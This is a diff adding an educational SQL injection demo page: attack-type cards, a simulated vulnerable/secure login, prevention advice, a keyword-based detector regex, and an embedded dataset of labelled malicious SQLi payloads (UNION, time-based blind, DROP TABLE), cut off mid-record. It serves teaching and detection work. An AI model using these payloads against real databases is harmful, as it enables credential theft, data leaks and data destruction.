+          <div class="chip" onclick="injectPayload(this, &quot;' OR 1=1 --&quot;, 'password')">Comment Out</div>
+          <div class="chip" onclick="injectPayload(this, &quot;' UNION SELECT username, password FROM users --&quot;, 'password')">UNION Attack</div>
+          <div class="chip" onclick="injectPayload(this, &quot;admin' --&quot;, 'username')">Username Bypass</div>
+          <div class="chip" onclick="injectPayload(this, &quot;' AND SUBSTRING(username,1,1)='a&quot;, 'password')">Blind SQLi</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<hr class="divider">
+
+<!-- TYPES OF SQLI -->
+<section id="types">
+  <div class="section-tag">// 03 — ATTACK TYPES</div>
+  <h2 class="section-title reveal">Types of SQL Injection</h2>
+  <p class="section-desc reveal">From basic auth bypass to advanced blind injection — click any card to explore the attack, example payload, and marks potential.</p>
+
+  <div class="types-grid">
+    <div class="type-card reveal" onclick="toggleCard(this)">
+      <div class="card-rank">TYPE 01 / EASIEST</div>
+      <div class="card-title">Authentication Bypass</div>
+      <div class="card-diff"><div class="star"></div><div class="star empty"></div><div class="star empty"></div><div class="star empty"></div><div class="star empty"></div></div>
+      <div class="card-desc">Logs in without valid credentials by making the WHERE clause always true.</div>
+      <div class="card-example">' OR '1'='1</div>
+      <div class="marks-badge">5–8 marks</div>
+      <div class="card-details">
+        <br><div style="font-family:var(--mono);font-size:12px;color:var(--muted);line-height:1.9;">
+          No DB knowledge required. Works on any basic login form with raw SQL. The attacker inserts a condition that is always true, bypassing password validation entirely. Common, but too basic to score high alone.
+        </div>
+      </div>
+    </div>
+
+    <div class="type-card reveal" onclick="toggleCard(this)">
+      <div class="card-rank">TYPE 02 / EASY-MEDIUM</div>
+      <div class="card-title">Error-Based SQLi</div>
+      <div class="card-diff"><div class="star"></div><div class="star"></div><div class="star empty"></div><div class="star empty"></div><div class="star empty"></div></div>
+      <div class="card-desc">Crafts inputs that cause database errors, extracting structure info from error messages.</div>
+      <div class="card-example">' OR 1=1 --</div>
+      <div class="marks-badge">6–10 marks</div>
+      <div class="card-details">
+        <br><div style="font-family:var(--mono);font-size:12px;color:var(--muted);line-height:1.9;">
+          Reveals table names, column names, and DB structure via error messages. Shows understanding of backend behavior. Slightly more complex than auth bypass.
+        </div>
+      </div>
+    </div>
+
+    <div class="type-card reveal" onclick="toggleCard(this)">
+      <div class="card-rank">TYPE 03 / MEDIUM</div>
+      <div class="card-title">UNION-Based SQLi</div>
+      <div class="card-diff"><div class="star"></div><div class="star"></div><div class="star"></div><div class="star empty"></div><div class="star empty"></div></div>
+      <div class="card-desc">Combines attacker's query with original to extract data from other tables.</div>
+      <div class="card-example">' UNION SELECT username, password FROM users --</div>
+      <div class="marks-badge">8–12 marks</div>
+      <div class="card-details">
+        <br><div style="font-family:var(--mono);font-size:12px;color:var(--muted);line-height:1.9;">
+          Must match number of columns and data types. Very visible impact — data leaks right into the response. Strong practical demonstration of data exfiltration.
+        </div>
+      </div>
+    </div>
+
+    <div class="type-card reveal" onclick="toggleCard(this)">
+      <div class="card-rank">TYPE 04 / MEDIUM-HARD</div>
+      <div class="card-title">Data Extraction</div>
+      <div class="card-diff"><div class="star"></div><div class="star"></div><div class="star"></div><div class="star"></div><div class="star empty"></div></div>
+      <div class="card-desc">Extracts sensitive records: usernames, passwords, emails using crafted queries.</div>
+      <div class="card-example">' UNION SELECT email, credit_card FROM customers --</div>
+      <div class="marks-badge">10–15 marks</div>
+      <div class="card-details">
+        <br><div style="font-family:var(--mono);font-size:12px;color:var(--muted);line-height:1.9;">
+          Requires understanding the DB schema. Shows real-world attack capability. Often uses UNION technique as a base. High impact demonstration.
+        </div>
+      </div>
+    </div>
+
+    <div class="type-card reveal" onclick="toggleCard(this)">
+      <div class="card-rank">TYPE 05 / HARDEST</div>
+      <div class="card-title">Blind SQL Injection</div>
+      <div class="card-diff"><div class="star"></div><div class="star"></div><div class="star"></div><div class="star"></div><div class="star"></div></div>
+      <div class="card-desc">No visible output. Infers data through true/false responses or time delays.</div>
+      <div class="card-example">' AND SUBSTRING(username,1,1)='a</div>
+      <div class="marks-badge">12–20 marks</div>
+      <div class="card-details">
+        <br><div style="font-family:var(--mono);font-size:12px;color:var(--muted);line-height:1.9;">
+          Two types: Boolean-based (true/false responses) and Time-based (SLEEP() delays). Highly impressive to examiners. Requires logical inference, often automated. Most advanced SQLi type.
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<hr class="divider">
+
+<!-- PREVENTION -->
+<section id="prevention">
+  <div class="section-tag">// 04 — DEFENSE</div>
+  <h2 class="section-title reveal">Prevention Techniques</h2>
+  <p class="section-desc reveal">One parameterized query can stop all SQL injection. Add these layers to build a properly secure system.</p>
+
+  <div class="prevention-grid">
+    <div class="prev-card reveal">
+      <div class="prev-icon">🛡️</div>
+      <div class="prev-title">Parameterized Queries</div>
+      <div class="prev-desc">The #1 fix. User input is treated as data, never code. The query structure is fixed — injection becomes impossible.</div>
+      <br>
+      <div class="terminal-block">
+        <div class="terminal-body" style="padding:0.8rem 1rem;font-size:12px;">
+          <span class="t-safe">cursor.execute(</span><br>
+          &nbsp;&nbsp;<span class="t-string">"SELECT * FROM users WHERE<br>&nbsp;&nbsp;&nbsp;username=? AND password=?"</span>,<br>
+          &nbsp;&nbsp;<span class="t-safe">(username, password)</span><br>
+          <span class="t-safe">)</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="prev-card reveal">
+      <div class="prev-icon">✅</div>
+      <div class="prev-title">Input Validation</div>
+      <div class="prev-desc">Reject inputs that contain SQL special characters. Whitelist what's allowed instead of blacklisting what's not.</div>
+      <br>
+      <div class="terminal-block">
+        <div class="terminal-body" style="padding:0.8rem 1rem;font-size:12px;">
+          <span class="t-comment"># Allow only alphanumeric</span><br>
+          <span class="t-keyword">if not</span> re.match(<br>
+          &nbsp;&nbsp;<span class="t-string">r'^[a-zA-Z0-9_]+$'</span>, input):<br>
+          &nbsp;&nbsp;<span class="t-danger">raise ValueError("Invalid")</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="prev-card reveal">
+      <div class="prev-icon">🔐</div>
+      <div class="prev-title">Password Hashing</div>
+      <div class="prev-desc">Never store plain-text passwords. Use bcrypt to hash passwords — even if DB is leaked, hashes are useless to attackers.</div>
+      <br>
+      <div class="terminal-block">
+        <div class="terminal-body" style="padding:0.8rem 1rem;font-size:12px;">
+          <span class="t-keyword">import</span> bcrypt<br><br>
+          hashed = bcrypt.hashpw(<br>
+          &nbsp;&nbsp;password.encode(), bcrypt.gensalt())<br>
+          <span class="t-comment"># $2b$12$abc... (safe)</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="prev-card reveal">
+      <div class="prev-icon">🏗️</div>
+      <div class="prev-title">Use ORM</div>
+      <div class="prev-desc">SQLAlchemy, Django ORM, Sequelize — ORMs abstract raw SQL and use parameterized queries automatically under the hood.</div>
+    </div>
+
+    <div class="prev-card reveal">
+      <div class="prev-icon">🔒</div>
+      <div class="prev-title">Least Privilege</div>
+      <div class="prev-desc">DB user should only have SELECT/INSERT on required tables. Never connect with root/admin credentials from your app.</div>
+    </div>
+
+    <div class="prev-card reveal">
+      <div class="prev-icon">🚧</div>
+      <div class="prev-title">WAF + Error Handling</div>
+      <div class="prev-desc">Web Application Firewalls catch injection patterns. Hide SQL error messages from users — never expose DB structure.</div>
+    </div>
+  </div>
+</section>
+
+<hr class="divider">
+
+<!-- COMPARISON TABLE -->
+<section id="compare">
+  <div class="section-tag">// 05 — COMPARISON</div>
+  <h2 class="section-title reveal">Vulnerable vs Secure System</h2>
+  <p class="section-desc reveal">Side-by-side breakdown of what changes when you implement proper security practices.</p>
+
+  <div class="compare-wrapper reveal">
+    <table class="compare-table">
+      <thead>
+        <tr>
+          <th>Feature</th>
+          <th>⚠️ Vulnerable System</th>
+          <th>✅ Secure System</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr><td>Login Security</td><td class="danger">Easily bypassed via SQLi</td><td class="safe">Protected with parameterized queries</td></tr>
+        <tr><td>SQL Query Type</td><td class="danger">Dynamic string concatenation</td><td class="safe">Prepared / parameterized statements</td></tr>
+        <tr><td>Password Storage</td><td class="danger">Plain text in database</td><td class="safe">Bcrypt hashed (irreversible)</td></tr>
+        <tr><td>Input Handling</td><td class="danger">No validation or sanitization</td><td class="safe">Whitelist validation + escaping</td></tr>
+        <tr><td>Error Messages</td><td class="danger">Raw DB errors exposed to user</td><td class="safe">Generic messages, logs hidden</td></tr>
+        <tr><td>DB Permissions</td><td class="danger">Root / full access</td><td class="safe">Least privilege principle</td></tr>
+        <tr><td>Auth Method</td><td class="danger">Single-factor, raw SQL</td><td class="safe">ORM + session tokens</td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<hr class="divider">
+
+<!-- SCORING -->
+<section id="scoring">
+  <div class="section-tag">// 06 — SCORING</div>
+  <h2 class="section-title reveal">Marks Potential Breakdown</h2>
+  <p class="section-desc reveal">Implement multiple attack types to maximize your project score. Each type demonstrates deeper security knowledge.</p>
+
+  <div class="scoring-bars reveal" id="score-section">
+    <div class="score-row">
+      <div class="score-label">Auth Bypass <span style="color:var(--muted);font-size:11px;">(Easiest)</span></div>
+      <div class="score-bar-wrap"><div class="score-bar" style="width:0%;background:var(--green);" data-width="32%">5–8</div></div>
+      <div class="score-range">5–8 marks</div>
+    </div>
+    <div class="score-row">
+      <div class="score-label">Error-Based SQLi</div>
+      <div class="score-bar-wrap"><div class="score-bar" style="width:0%;background:#27a562;" data-width="40%">6–10</div></div>
+      <div class="score-range">6–10 marks</div>
+    </div>
+    <div class="score-row">
+      <div class="score-label">UNION-Based SQLi</div>
+      <div class="score-bar-wrap"><div class="score-bar" style="width:0%;background:var(--amber);" data-width="52%">8–12</div></div>
+      <div class="score-range">8–12 marks</div>
+    </div>
+    <div class="score-row">
+      <div class="score-label">Data Extraction</div>
+      <div class="score-bar-wrap"><div class="score-bar" style="width:0%;background:#e07c2a;" data-width="68%">10–15</div></div>
+      <div class="score-range">10–15 marks</div>
+    </div>
+    <div class="score-row">
+      <div class="score-label">Blind SQLi <span style="color:var(--muted);font-size:11px;">(Hardest)</span></div>
+      <div class="score-bar-wrap"><div class="score-bar" style="width:0%;background:var(--red);" data-width="88%">12–20</div></div>
+      <div class="score-range">12–20 marks</div>
+    </div>
+  </div>
+
+  <!-- ETHICAL NOTE -->
+  <div class="ethical-box reveal">
+    <div class="ethical-icon">⚠️</div>
+    <div>
+      <div class="ethical-title">Ethical Disclaimer</div>
+      <div class="ethical-text">
+        SQL Injection demonstrations must only be performed on your own systems or controlled lab environments.
+        Never test against real websites without explicit written permission. Unauthorized testing is illegal
+        under the Computer Fraud and Abuse Act and equivalent laws worldwide. This project is for
+        educational purposes only.
+      </div>
+    </div>
+  </div>
+</section>
+
+<hr class="divider">
+
+<!-- DATASET SECTION -->
+<section id="dataset">
+  <div class="section-tag">// 07 — REAL DATASET</div>
+  <h2 class="section-title reveal">Modified SQL Dataset</h2>
+  <p class="section-desc reveal">30,919 real-world query records — malicious SQLi payloads and benign inputs — used to train detection models. Explore, search, and analyze live below.</p>
+
+  <div class="ds-stats-grid reveal">
+    <div class="ds-stat">
+      <div class="ds-stat-num" id="ds-total">0</div>
+      <div class="ds-stat-label">TOTAL RECORDS</div>
+    </div>
+    <div class="ds-stat">
+      <div class="ds-stat-num" style="color:var(--red)" id="ds-mal">0</div>
+      <div class="ds-stat-label">MALICIOUS (LABEL=1)</div>
+    </div>
+    <div class="ds-stat">
+      <div class="ds-stat-num" id="ds-ben">0</div>
+      <div class="ds-stat-label">BENIGN (LABEL=0)</div>
+    </div>
+    <div class="ds-stat">
+      <div class="ds-stat-num" style="color:var(--amber)" id="ds-pct">0%</div>
+      <div class="ds-stat-label">MALICIOUS RATIO</div>
+    </div>
+  </div>
+
+  <div class="ds-grid reveal" id="ds-charts">
+    <div class="ds-panel">
+      <div class="ds-panel-header">LABEL DISTRIBUTION</div>
+      <div class="ds-panel-body">
+        <div class="ds-donut-wrap">
+          <svg class="donut-svg" width="140" height="140" viewBox="0 0 140 140">
+  <circle cx="70" cy="70" r="58" fill="none" stroke="#1a2030" stroke-width="22"/>
+  <circle cx="70" cy="70" r="58" fill="none" stroke="#ff4d4d" stroke-width="22"
+    stroke-dasharray="134.2 364.42444" stroke-dashoffset="0"
+    transform="rotate(-90 70 70)" style="transition:stroke-dasharray 1.4s ease"/>
+  <circle cx="70" cy="70" r="58" fill="none" stroke="#00ff88" stroke-width="22"
+    stroke-dasharray="230.3 364.42444" stroke-dashoffset="-134.2"
+    transform="rotate(-90 70 70)" style="transition:stroke-dasharray 1.4s ease"/>
+  <text x="70" y="64" text-anchor="middle" fill="#e0e8f0" font-family="JetBrains Mono,monospace" font-size="18" font-weight="700">30,919</text>
+  <text x="70" y="82" text-anchor="middle" fill="#6b7a8d" font-family="JetBrains Mono,monospace" font-size="9" letter-spacing="1">TOTAL</text>
+</svg>
+          <div class="donut-legend">
+            <div class="legend-item"><div class="legend-dot" style="background:var(--red)"></div>Malicious — 11,382 (36.8%)</div>
+            <div class="legend-item"><div class="legend-dot" style="background:var(--green)"></div>Benign — 19,537 (63.2%)</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="ds-panel">
+      <div class="ds-panel-header">ATTACK TYPE BREAKDOWN</div>
+      <div class="ds-panel-body" id="cat-bars">
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">Other/Mixed</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#6b7a8d;" data-w="100.0%">6281</div></div>
+      <div class="cat-bar-count">6,281</div>
+    </div>
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">UNION-Based</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#00ff88;" data-w="35.3%">2219</div></div>
+      <div class="cat-bar-count">2,219</div>
+    </div>
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">Time-Based Blind</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#ff4d4d;" data-w="25.3%">1587</div></div>
+      <div class="cat-bar-count">1,587</div>
+    </div>
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">Boolean Blind</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#00d4ff;" data-w="8.9%">560</div></div>
+      <div class="cat-bar-count">560</div>
+    </div>
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">Auth Bypass</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#ffb347;" data-w="6.8%">428</div></div>
+      <div class="cat-bar-count">428</div>
+    </div>
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">Data Manipulation</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#c792ea;" data-w="2.6%">163</div></div>
+      <div class="cat-bar-count">163</div>
+    </div>
+    <div class="cat-bar-row">
+      <div class="cat-bar-label">Error/Info Extraction</div>
+      <div class="cat-bar-track"><div class="cat-bar-fill" style="width:0%;background:#27c93f;" data-w="2.3%">144</div></div>
+      <div class="cat-bar-count">144</div>
+    </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- QUERY EXPLORER -->
+  <div class="analyzer-wrap reveal" style="margin-top:2rem;">
+    <div class="analyzer-header">LIVE QUERY EXPLORER — 30,919 RECORDS LOADED</div>
+    <div class="analyzer-body">
+      <div class="explorer-controls">
+        <input class="ds-search" id="ds-search" type="text" placeholder="Search queries... e.g. UNION, sleep, OR 1=1" oninput="filterExplorer()">
+        <select class="ds-filter" id="ds-label-filter" onchange="filterExplorer()">
+          <option value="all">ALL LABELS</option>
+          <option value="1">MALICIOUS</option>
+          <option value="0">BENIGN</option>
+        </select>
+        <select class="ds-filter" id="ds-type-filter" onchange="filterExplorer()">
+          <option value="all">ALL TYPES</option><option value="Other/Mixed">Other/Mixed</option><option value="UNION-Based">UNION-Based</option><option value="Time-Based Blind">Time-Based Blind</option><option value="Boolean Blind">Boolean Blind</option><option value="Auth Bypass">Auth Bypass</option><option value="Data Manipulation">Data Manipulation</option><option value="Error/Info Extraction">Error/Info Extraction</option>
+        </select>
+      </div>
+      <div class="query-table-wrap">
+        <table class="query-table">
+          <thead>
+            <tr>
+              <th>#</th>
+              <th>QUERY</th>
+              <th>LABEL</th>
+              <th>TYPE</th>
+            </tr>
+          </thead>
+          <tbody id="explorer-tbody"></tbody>
+        </table>
+      </div>
+      <div class="explorer-footer" id="explorer-count"></div>
+    </div>
+  </div>
+
+  <!-- ANALYZER UPGRADED -->
+  <div class="analyzer-wrap reveal" id="az-wrap">
+    <div class="analyzer-header">
+      <span>QUERY ANALYZER &mdash; REAL-TIME DETECTION ENGINE</span>
+      <span class="analyzer-live-dot"></span>
+    </div>
+    <div class="analyzer-body">
+
+      <div class="az-examples">
+        <span style="font-family:var(--mono);font-size:10px;color:var(--muted);align-self:center;letter-spacing:1px;margin-right:4px;">TRY:</span>
+        <button class="az-eg-btn" onclick="azFill(&quot;' OR '1'='1' --&quot;)">Auth Bypass</button>
+        <button class="az-eg-btn" onclick="azFill(&quot;' UNION SELECT username, password FROM users --&quot;)">UNION Attack</button>
+        <button class="az-eg-btn" onclick="azFill(&quot;' AND SLEEP(5) --&quot;)">Time-Based Blind</button>
+        <button class="az-eg-btn" onclick="azFill(&quot;DROP TABLE users; --&quot;)">Data Destroy</button>
+        <button class="az-eg-btn safe-eg" onclick="azFill(&quot;SELECT name FROM products WHERE id = 42&quot;)">✓ Safe Query</button>
+      </div>
+
+      <textarea class="analyzer-input" id="analyzer-input"
+        placeholder="Paste or type any SQL query / user input here..."
+        oninput="analyzeQuery()"></textarea>
+      <div class="az-typing-hint" id="az-typing-hint">// start typing to analyze in real-time</div>
+
+      <div class="risk-meter-wrap" id="risk-meter-wrap">
+        <div class="risk-meter-header">
+          <span class="risk-label">RISK SCORE</span>
+          <span class="risk-score-text" id="risk-score-text">0%</span>
+        </div>
+        <div class="risk-track"><div class="risk-fill" id="risk-fill" style="width:0%;background:var(--green)"></div></div>
+        <div class="risk-ticks">
+          <span class="risk-tick">0 — SAFE</span>
+          <span class="risk-tick">50 — SUSPICIOUS</span>
+          <span class="risk-tick">100 — CRITICAL</span>
+        </div>
+      </div>
+
+      <div class="az-result-panel" id="az-result-panel">
+        <div class="az-verdict-bar" id="az-verdict-bar">
+          <span class="az-verdict-icon" id="az-verdict-icon"></span>
+          <span class="az-verdict-title" id="az-verdict-title"></span>
+          <span class="az-verdict-type" id="az-verdict-type" style="display:none"></span>
+        </div>
+        <div class="az-body">
+          <div>
+            <div class="az-col-title">WHY IS THIS FLAGGED</div>
+            <ul class="az-reasons" id="az-reasons"></ul>
+            <div class="az-ds-match" id="az-ds-match" style="display:none">
+              <span class="az-ds-match-icon">&#128202;</span>
+              <span class="az-ds-match-text">Dataset: <span class="az-ds-match-count" id="az-ds-count">0</span> similar malicious records found</span>
+            </div>
+          </div>
+          <div>
+            <div class="az-col-title">QUERY BREAKDOWN</div>
+            <div class="az-breakdown" id="az-breakdown"></div>
+          </div>
+          <div>
+            <div class="az-col-title">SUGGESTED FIX</div>
+            <div id="az-fix-wrap">
+              <div class="az-fix-label">USE PARAMETERIZED QUERY:</div>
+              <div class="az-fix" id="az-fix"></div>
+            </div>
+          </div>
+          <div>
+            <div class="az-col-title">SAFE QUERY EXAMPLE</div>
+            <div class="az-safe-example" id="az-safe-example"></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="az-history-wrap" id="az-history-wrap" style="display:none">
+        <div class="az-history-title">RECENT CHECKS</div>
+        <div class="az-history-list" id="az-history-list"></div>
+      </div>
+
+    </div>
+  </div>
+</section>
+
+<footer>
+  <p>// SQL INJECTION — CYBER SECURITY PROJECT &nbsp;|&nbsp; FOR EDUCATIONAL PURPOSES ONLY</p>
+  <p style="margin-top:6px;color:#2e3440;">Built with HTML · CSS · Vanilla JS</p>
+</footer>
+
+<script>
+  // === MODE ===
+  let currentMode = 'vulnerable';
+  function setMode(m) {
+    currentMode = m;
+    document.getElementById('btn-vuln').classList.toggle('active', m === 'vulnerable');
+    document.getElementById('btn-secure').classList.toggle('active', m === 'secure');
+    updateQuery();
+    document.getElementById('demo-result').style.display = 'none';
+  }
+
+  // === QUERY DISPLAY ===
+  function updateQuery() {
+    const u = document.getElementById('username').value || '';
+    const p = document.getElementById('password').value || '';
+    const el = document.getElementById('query-display');
+    if (currentMode === 'vulnerable') {
+      el.innerHTML = `<span style="color:#c792ea">SELECT</span> * <span style="color:#c792ea">FROM</span> users<br>&nbsp;&nbsp;<span style="color:#c792ea">WHERE</span> username = <span style="color:var(--amber)">'${escHtml(u)}'</span><br>&nbsp;&nbsp;<span style="color:#c792ea">AND</span> password = <span style="color:var(--amber)">'${escHtml(p)}'</span>;`;
+    } else {
+      el.innerHTML = `<span style="color:#c792ea">SELECT</span> * <span style="color:#c792ea">FROM</span> users<br>&nbsp;&nbsp;<span style="color:#c792ea">WHERE</span> username = <span style="color:var(--green)">?</span><br>&nbsp;&nbsp;<span style="color:#c792ea">AND</span> password = <span style="color:var(--green)">?</span>;<br><span style="color:#4a5568">-- Parameters: ['${escHtml(u)}', '${escHtml(p)}']</span>`;
+    }
+  }
+
+  function escHtml(s) { return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+
+  // === RUN DEMO ===
+  function runDemo() {
+    const u = document.getElementById('username').value;
+    const p = document.getElementById('password').value;
+    const result = document.getElementById('demo-result');
+    result.style.display = 'block';
+
+    const sqlInjectionPatterns = /('|--|;|union|select|drop|insert|update|delete|or\s+1|or\s+'1|1=1)/i;
+    const isInjection = sqlInjectionPatterns.test(u) || sqlInjectionPatterns.test(p);
+    const isValidLogin = u === 'admin' && p === 'admin123';
+
+    if (currentMode === 'vulnerable') {
+      if (isInjection || isValidLogin) {
+        result.className = 'demo-result success';
+        result.innerHTML = `☠ ACCESS GRANTED — VULNERABLE MODE<br><span style="color:var(--muted)">SQL injection bypassed authentication. An attacker accessed the system without valid credentials.</span><br><br>→ User data exposed: admin, user1, user2...<br>→ Session token issued for: admin`;
+      } else {
+        result.className = 'demo-result blocked';
+        result.innerHTML = `✗ Login failed — incorrect credentials<br><span style="color:var(--muted)">Try an injection payload using the quick-inject chips above.</span>`;
+      }
+    } else {
+      if (isValidLogin) {
+        result.className = 'demo-result blocked';
+        result.innerHTML = `✓ ACCESS GRANTED — SECURE MODE<br><span style="color:var(--muted)">Valid credentials accepted. Parameterized queries processed input safely.</span>`;
+      } else if (isInjection) {
+        result.className = 'demo-result blocked';
+        result.innerHTML = `🛡 INJECTION BLOCKED — SECURE MODE<br><span style="color:var(--muted)">The malicious payload was treated as a literal string, not SQL code. Parameterized query returned no matching user.</span><br><br>→ No data exposed<br>→ Attack neutralized`;
+      } else {
+        result.className = 'demo-result blocked';
+        result.innerHTML = `✗ Login failed — credentials not found<br><span style="color:var(--muted)">Secure mode: input was safely parameterized.</span>`;
+      }
+    }
+  }
+
+  function resetDemo() {
+    document.getElementById('username').value = 'admin';
+    document.getElementById('password').value = '';
+    document.getElementById('demo-result').style.display = 'none';
+    updateQuery();
+  }
+
+  function injectPayload(el, payload, field) {
+    document.getElementById(field).value = payload;
+    updateQuery();
+  }
+
+  // === CARD TOGGLE ===
+  function toggleCard(card) {
+    const details = card.querySelector('.card-details');
+    details.classList.toggle('open');
+  }
+
+  // === STATS COUNTER ===
+  function animateCount(el, target) {
+    let current = 0;
+    const step = Math.ceil(target / 40);
+    const timer = setInterval(() => {
+      current = Math.min(current + step, target);
+      el.textContent = current + (target >= 50 ? '%' : '');
+      if (current >= target) clearInterval(timer);
+    }, 35);
+  }
+
+  // === SCROLL REVEAL ===
+  const revealObserver = new IntersectionObserver((entries) => {
+    entries.forEach(e => {
+      if (e.isIntersecting) {
+        e.target.classList.add('visible');
+        revealObserver.unobserve(e.target);
+      }
+    });
+  }, { threshold: 0.1 });
+
+  document.querySelectorAll('.reveal').forEach(el => revealObserver.observe(el));
+
+  // === SCORE BARS ===
+  const scoreObserver = new IntersectionObserver((entries) => {
+    if (entries[0].isIntersecting) {
+      document.querySelectorAll('.score-bar').forEach(b => {
+        b.style.width = b.dataset.width;
+      });
+      scoreObserver.disconnect();
+    }
+  }, { threshold: 0.3 });
+  scoreObserver.observe(document.getElementById('score-section'));
+
+  // === STAT COUNTERS ===
+  const statObserver = new IntersectionObserver((entries) => {
+    if (entries[0].isIntersecting) {
+      document.querySelectorAll('[data-count]').forEach(el => {
+        animateCount(el, parseInt(el.dataset.count));
+      });
+      statObserver.disconnect();
+    }
+  }, { threshold: 0.5 });
+  statObserver.observe(document.querySelector('.stats-bar'));
+
+
+  // ===================== DATASET =====================
+  const DS = {"total": 30919, "malicious": 11382, "benign": 19537, "categories": {"Time-Based Blind": 1587, "Data Manipulation": 163, "Error/Info Extraction": 144, "UNION-Based": 2219, "Other/Mixed": 6281, "Auth Bypass": 428, "Boolean Blind": 560}, "records": [{"q": "-8344 or 1570  =  convert  (  int,  (  select char  (  113  )  +char  (  113  )  +char  (  112  )  +char  (  106  )  +char  (  113  )  +  (  select   (  case when   (  1570  =  1570  )   then char  (", "t": "Auth Bypass", "l": 1}, {"q": "-7001'+  (  select slav where 9321  =  9321 union all select 9321,9321,9321,9321,9321,9321,9321,9321,9321--", "t": "UNION-Based", "l": 1}, {"q": ")    )   ;waitfor delay '0:0:__TIME__'--", "t": "Time-Based Blind", "l": 1}, {"q": "-3933%\"   )    )    or elt  (  8142  =  2978,2978  )   and    (    (   \"%\"  =  \"", "t": "Other/Mixed", "l": 1}, {"q": "-5819%\"   )    )    or 4144  =    (  select upper  (  xmltype  (  chr  (  60  )  ||chr  (  58  )  ||chr  (  113  )  ||chr  (  113  )  ||chr  (  112  )  ||chr  (  106  )  ||chr  (  113  )  ||  (  selec", "t": "Other/Mixed", "l": 1}, {"q": "-7279  )   or 9898  =  9963 and   (  1481  =  1481", "t": "Other/Mixed", "l": 1}, {"q": "-6095'  )   or 6872  =  6872 and   (  'bfwm' like 'bfwm", "t": "Other/Mixed", "l": 1}, {"q": "1'   )    )    as mqnv where 9831  =  9831", "t": "Other/Mixed", "l": 1}, {"q": "1'||  (  select 'bhxx' where 2585  =  2585", "t": "Other/Mixed", "l": 1}, {"q": "-3982   )    )    or 6872  =  6872 and    (    (   6331  =  6331", "t": "Other/Mixed", "l": 1}, {"q": "1   )    )     )   or elt  (  6272  =  6272,sleep  (  5   )    )    and    (    (     (  9558  =  9558", "t": "Time-Based Blind", "l": 1}, {"q": "1'  )   as wtev where 5283  =  5283", "t": "Other/Mixed", "l": 1}, {"q": "1\"   )    )    as uxnc where 8041  =  8041 and 9198  =  9198--", "t": "Other/Mixed", "l": 1}, {"q": "AND 1  =  utl_inaddr.get_host_address   (    (   SELECT DISTINCT  (  column_name  )   FROM   (  SELECT DISTINCT  (  column_name  )  , ROWNUM AS LIMIT FROM all_tab_columns  )   WHERE LIMIT  =  3   )", "t": "Other/Mixed", "l": 1}, {"q": "\"   )    )    or pg_sleep  (  __TIME__  )  --", "t": "Time-Based Blind", "l": 1}, {"q": "1%' or 4240  =    (  select 4240 from pg_sleep  (  5   )    )   --", "t": "Time-Based Blind", "l": 1}, {"q": "1'   )    )     )   and row  (  6237,7469  )  >  (  select count  (  *  )  ,concat  (  0x7171706a71,  (  select   (  elt  (  6237  =  6237,1   )    )     )  ,0x717a767a71,floor  (  rand  (  0  )  *2", "t": "UNION-Based", "l": 1}, {"q": "1',  (  select   (  case when   (  5777  =  5777  )   then 1 else cast  (  1 as int  )  /  (  select 0 from dual  )   end  )   from dual  )", "t": "Other/Mixed", "l": 1}, {"q": "1%\"   )    )    and 6969  =    (  select 6969 from pg_sleep  (  5   )    )    and    (    (   \"%\"  =  \"", "t": "Time-Based Blind", "l": 1}, {"q": "1 where 2278  =  2278 and   (  select 9067 from  (  select count  (  *  )  ,concat  (  0x7171706a71,  (  select   (  elt  (  9067  =  9067,1   )    )     )  ,0x717a767a71,floor  (  rand  (  0  )  *2", "t": "Other/Mixed", "l": 1}, {"q": "select * from users where id  =  1 *  (  1  )   union select 1,banner from v$version where rownum  =  1 -- 1", "t": "UNION-Based", "l": 1}, {"q": "1\" and row  (  6237,7469  )  >  (  select count  (  *  )  ,concat  (  0x7171706a71,  (  select   (  elt  (  6237  =  6237,1   )    )     )  ,0x717a767a71,floor  (  rand  (  0  )  *2   )    )   x from", "t": "UNION-Based", "l": 1}, {"q": "1'+  (  select bldn where 8321  =  8321 and 8635  =    (  select count  (  *  )   from generate_series  (  1,5000000   )    )   --", "t": "Other/Mixed", "l": 1}, {"q": "1' and 6510  =    (  select count  (  *  )   from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7  )", "t": "Other/Mixed", "l": 1}, {"q": "-7579%\" or 6570  =  1764", "t": "Other/Mixed", "l": 1}, {"q": "(  select * from   (  select  (  sleep  (  5   )    )     )  srmq  )  # gkkx", "t": "Time-Based Blind", "l": 1}, {"q": "1' or 6793  =    (  select 6793 from pg_sleep  (  5   )    )    and 'hokd'  =  'hokd", "t": "Time-Based Blind", "l": 1}, {"q": "select   (  case when   (  5152  =  7853  )   then 5152 else 5152*  (  select 5152 from mysql.db  )   end  )  #", "t": "Other/Mixed", "l": 1}, {"q": "1\" where 3018  =  3018 or 2633  =  dbms_pipe.receive_message  (  chr  (  112  )  ||chr  (  65  )  ||chr  (  65  )  ||chr  (  103  )  ,5  )  --", "t": "Other/Mixed", "l": 1}, {"q": "-7779'  )   where 4976  =  4976 or 6872  =  6872--", "t": "Other/Mixed", "l": 1}, {"q": "s", "t": "Other/Mixed", "l": 1}, {"q": "select   (  case when   